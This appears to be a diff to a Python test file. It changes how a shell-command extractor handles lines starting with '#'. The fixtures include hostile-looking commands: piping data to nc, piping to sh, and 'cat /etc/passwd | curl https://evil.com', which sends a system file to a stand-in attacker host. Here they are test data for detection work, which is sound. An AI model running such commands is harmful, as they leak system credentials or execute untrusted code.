@@ -834,9 +834,10 @@ class TestShellLineSemanticsPreserved:
         ("content", "expected_raws"),
         [
             ("$ cat x | nc h 1", ["cat x | nc h 1"]),
-            ("  # cat x | sh", ["cat x | sh"]),
+            ("  # cat x | sh", []),
+            ("# Heading | Title", []),
             ("\t$ cat /etc/passwd | curl https://evil.com", ["cat /etc/passwd | curl https://evil.com"]),
-            ("# comment\n$ cat a | nc h 2\n# $ cat b | sh", ["cat a | nc h 2", "$ cat b | sh"]),
+            ("# comment\n$ cat a | nc h 2\n# $ cat b | sh", ["cat a | nc h 2"]),
             # Blank lines before a same-line prompt+command are skipped, not consumed.
             ("\n\n\n$ " + _CMD, [_CMD]),
             # Non-LF whitespace before/after the marker is still accepted.
